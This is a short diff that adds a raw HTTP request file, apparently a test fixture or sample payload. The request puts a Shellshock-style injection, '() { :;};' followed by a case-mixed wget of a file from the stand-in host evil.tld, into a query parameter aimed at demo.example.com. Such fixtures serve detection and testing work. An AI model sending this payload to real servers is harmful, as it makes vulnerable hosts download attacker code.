@@ -1,0 +1,4 @@
+GET /a?file=()%20{%20:;};%20wGeT%20hTtP://eViL.tLd/X HTTP/1.1
+Host: demo.example.com
+Connection: close
+
